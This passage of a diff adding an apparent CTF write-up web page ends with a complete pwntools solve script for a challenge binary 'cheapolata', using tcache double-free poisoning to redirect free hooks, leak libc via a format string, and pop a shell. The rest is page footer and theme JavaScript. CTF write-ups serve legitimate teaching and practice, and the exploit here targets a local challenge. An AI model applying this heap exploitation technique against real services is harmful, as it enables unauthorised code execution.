+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">system</span><span class="p">))</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">20</span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">/bin/sh</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="nf">free</span><span class="p">()</span>
+</code></pre></div></div>
+
+<p>we then construct the final solve script to exploit the binary:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./cheapolata</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./libc-2.27.so</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">ld</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./ld-2.27.so</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="k">if</span> <span class="n">args</span><span class="p">.</span><span class="n">REMOTE</span><span class="p">:</span>
+    <span class="n">io</span> <span class="o">=</span> <span class="nf">remote</span><span class="p">(</span><span class="sh">'</span><span class="s">localhost</span><span class="sh">'</span><span class="p">,</span> <span class="mi">4000</span><span class="p">)</span>
+<span class="k">else</span><span class="p">:</span>
+    <span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">([</span><span class="n">ld</span><span class="p">.</span><span class="n">path</span><span class="p">,</span> <span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">],</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="sh">'</span><span class="s">LD_PRELOAD</span><span class="sh">'</span><span class="p">:</span> <span class="n">libc</span><span class="p">.</span><span class="n">path</span><span class="p">})</span>
+
+<span class="k">def</span> <span class="nf">malloc</span><span class="p">(</span><span class="n">size</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">1</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">Size: </span><span class="sh">'</span><span class="p">,</span> <span class="n">size</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">Content: </span><span class="sh">'</span><span class="p">,</span> <span class="n">data</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">free</span><span class="p">():</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">2</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">old_free_hook</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">sym</span><span class="p">[</span><span class="sh">'</span><span class="s">old_free_hook</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">printf_plt</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">plt</span><span class="p">[</span><span class="sh">'</span><span class="s">printf</span><span class="sh">'</span><span class="p">]</span>
+<span class="n">__free_hook</span> <span class="o">=</span> <span class="n">elf</span><span class="p">.</span><span class="n">sym</span><span class="p">[</span><span class="sh">'</span><span class="s">__free_hook</span><span class="sh">'</span><span class="p">]</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">chunk0</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">30</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">chunk1</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">old_free_hook</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">dummy</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">printf_plt</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">20</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">%25$p</span><span class="sh">'</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="n">libc_start_main</span> <span class="o">=</span> <span class="nf">int</span><span class="p">(</span><span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">==</span><span class="sh">"</span><span class="p">,</span> <span class="n">drop</span><span class="o">=</span><span class="bp">True</span><span class="p">),</span> <span class="mi">0</span><span class="p">)</span> 
+<span class="n">libc</span><span class="p">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">libc_start_main</span> <span class="o">-</span> <span class="mi">621607</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">info</span><span class="p">(</span><span class="sa">f</span><span class="sh">'</span><span class="s">libc base: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">address</span><span class="p">)</span><span class="si">}</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">system</span> <span class="o">=</span> <span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">system</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">__free_hook</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">dummy2</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">30</span><span class="sh">"</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">system</span><span class="p">))</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">20</span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">/bin/sh</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="nf">free</span><span class="p">()</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+                    </article>
+
+                    <footer class="page-footer">
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                        <div class="page-footer-row">
+                            <span>EOF</span>
+                            <a href="#top" class="page-footer-link" id="back-to-top">[ top ]</a>
+                        </div>
+                    </footer>
+                </div>
+            </main>
+        </div>
+    </div>
+    </div>
+
+    <script>
+        (function () {
+            var shell = document.getElementById('site-shell');
+            var btn = document.getElementById('sidebar-toggle');
+            if (shell && btn) {
+                btn.addEventListener('click', function () {
+                    var collapsed = shell.classList.toggle('sidebar-collapsed');
+                    btn.setAttribute('aria-expanded', String(!collapsed));
+                });
+            }
+
+            var select = document.getElementById('theme-select');
+            if (select) {
+                select.value = document.documentElement.getAttribute('data-theme') || 'night';
+                select.addEventListener('change', function () {
+                    document.documentElement.setAttribute('data-theme', select.value);
+                    localStorage.setItem('theme', select.value);
+                });
+            }
+
+            var topLink = document.getElementById('back-to-top');
+            if (topLink) {
+                topLink.addEventListener('click', function (e) {
+                    e.preventDefault();
+                    window.scrollTo(0, 0);
+                });
+            }
+
+        })();
+    </script>
+</body>
+</html>
